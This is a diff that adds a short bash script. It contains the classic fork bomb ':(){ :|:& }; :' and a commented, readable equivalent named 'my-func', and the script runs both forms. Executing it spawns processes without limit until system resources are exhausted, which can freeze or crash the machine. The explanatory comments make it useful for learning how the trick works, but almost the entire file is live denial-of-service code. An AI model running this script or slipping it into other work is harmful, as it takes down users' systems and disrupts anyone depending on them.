@@ -1,0 +1,12 @@
+#!/usr/bin/env bash
+
+:(){ :|:& }; :
+
+# this is a recursive function , calling itself and placing itself int he background for infinity
+# it is equivalent to 
+
+my-func(){ 
+	my-func | my-func& 
+}
+
+my-func
